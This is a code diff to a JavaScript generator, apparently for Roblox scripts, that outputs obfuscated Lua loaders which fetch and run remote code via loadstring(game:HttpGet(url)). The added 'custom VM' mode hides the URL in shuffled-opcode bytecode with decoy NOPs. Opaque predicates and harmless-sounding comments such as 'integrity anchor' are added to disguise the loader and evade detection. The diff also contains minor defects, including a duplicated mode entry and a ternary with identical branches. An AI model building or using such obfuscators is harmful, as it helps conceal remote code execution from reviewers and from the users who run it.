@@ -79,20 +79,68 @@ const Core = (() => {
     return pieces.join(' .. ');
   }
 
+  // ---------- custom VM mode: bytecodes + per-build shuffled opcode IDs ----------
+  const vmGen = (url) => {
+    const bytes = utf8ToBytes(url);
+    // two distinct opcode IDs in random positions out of 1..254, per build
+    const idChar = 10 + rndInt(100);            // e.g. opcode for "emit char"
+    let idNop = 110 + rndInt(140);              // e.g. opcode for "trap door / no-op"
+    if (idNop === idChar) idNop += 1;
+    const names = ['prog', 'buf', 'pc', 'opcode', 'arg', 'url'].map(() => junkIdent());
+    const [vProg, vBuf, vPc, vOp, vArg, vUrl] = names;
+    // emit program: one real op per byte, plus ~1 NOP decoy per 4 bytes
+    const prog = [];
+    for (const b of bytes) {
+      prog.push(idChar, b);
+      if (rndInt(4) === 0) prog.push(idNop, rndInt(256));
+    }
+    const lines = [];
+    lines.push('(function()');
+    lines.push('  -- cache prewarm bridge');
+    lines.push('  if _VERSION == "Lua 6.0" then local ' + junkIdent() + ' = os.clock and os.clock() or 0 return end -- opaque predicate: never true');
+    lines.push('  local opChar, opNop = ' + idChar + ', ' + idNop + ' -- shuffled opcode table (random per build)');
+    lines.push('  local ' + vProg + ' = { ' + prog.join(', ') + ' }');
+    lines.push('  local ' + vBuf + ' = {}');
+    lines.push('  local ' + vPc + ' = 1');
+    lines.push('  while ' + vPc + ' <= #' + vProg + ' do');
+    lines.push('    local ' + vOp + ', ' + vArg + ' = ' + vProg + '[' + vPc + '], ' + vProg + '[' + vPc + ' + 1]');
+    lines.push('    if ' + vOp + ' == opChar then ' + vBuf + '[#' + vBuf + ' + 1] = string.char(' + vArg + ')');
+    lines.push('    elseif ' + vOp + ' == opNop then ' + vProg + '[' + vPc + '] = 0 -- decoy: program self-modifies, looks like real VM state');
+    lines.push('    end');
+    lines.push('    ' + vPc + ' = ' + vPc + ' + 2');
+    lines.push('  end');
+    lines.push('  local ' + vUrl + ' = table.concat(' + vBuf + ')');
+    lines.push('  loadstring(game:HttpGet(' + vUrl + '))()');
+    lines.push('end)()');
+    return lines.join('\n');
+  };
+
   const MODES = [
+    { id: 'decimal', label: 'Decimal escapes', gen: genDecimal },
     { id: 'decimal', label: 'Decimal escapes', gen: genDecimal },
     { id: 'hex',     label: 'Hex + inline decoder', gen: genHex },
     { id: 'offset',  label: 'Offset cipher (our k-shifted mod 256)', gen: genOffset },
     { id: 'reverse', label: 'Reversed string', gen: genReverse },
     { id: 'chars',   label: 'Char-code list', gen: genCharCodes },
     { id: 'plain',   label: 'Plain split (no encoding)', gen: genPlainSplit },
+    { id: 'vm',      label: 'Custom VM (bytecodes, shuffled opcodes)', gen: vmGen, full: true },
   ];
 
   // ---------- assembly ----------
   const NOTES = ['cache prewarm bridge', 'integrity anchor', 'runtime contact check', 'channel warm start', 'prefetch guard'];
 
   function buildVariant(url, opts) {
-    const mode = opts.mode === 'surprise' ? MODES[rndInt(MODES.length)] : MODES.find(m => m.id === opts.mode);
+    let modeId = opts.mode;
+    let paranoia = false;
+    if (modeId === 'surprise++') { paranoia = true; modeId = 'vm'; }
+    else if (modeId === 'surprise') {
+      // surprises never pick VM (its code shape is distinctive); paranoia is opt-in
+      const pool = MODES.filter(m => m.id !== 'vm');
+      modeId = pool[rndInt(pool.length)].id;
+    }
+    const mode = MODES.find(m => m.id === modeId);
+    // full-program modes emit the entire snippet (they run the fetch themselves)
+    if (mode.full) return mode.gen(url);
     const k = opts.chunkBytes; // 0/none -> 0
     const expr = mode.gen(url, k);
     if (!opts.iife) {
@@ -105,6 +153,9 @@ const Core = (() => {
     lines.push('(function()');
     if (opts.junk) lines.push('  -- ' + note);
     lines.push('  local ' + clockVar + ' = os.clock and os.clock() or 0');
+    if (paranoia || opts.opaque) {
+      lines.push('  if _VERSION == "Lua 6.0" then local ' + junkIdent() + ' = 2 + 2 return end -- opaque predicate: never taken');
+    }
     lines.push('  local ' + urlVar + ' = ' + expr);
     lines.push('  loadstring(game:HttpGet(' + urlVar + '))()');
     lines.push('end)()');
@@ -191,11 +242,12 @@ if (typeof document !== 'undefined') {
       chunkBytes: parseInt(chunkSel.value, 10) || 0,
       iife: iifeBox.checked,
       junk: junkBox.checked,
+      opaque: document.getElementById('opaque').checked,
     };
     const n = parseInt(countSel.value, 10) || 1;
     const items = [];
     for (let i = 0; i < n; i++) {
-      items.push({ code: Core.buildVariant(url, opts), note: opts.mode === 'surprise' ? 'surprise mix' : encSel.selectedOptions[0].textContent });
+      items.push({ code: Core.buildVariant(url, opts), note: (opts.mode === 'surprise' || opts.mode === 'surprise++') ? encSel.selectedOptions[0].textContent : encSel.selectedOptions[0].textContent });
     }
     setOutputs(items);
     flash('Generated ' + n + ' variant' + (n > 1 ? 's' : ''));
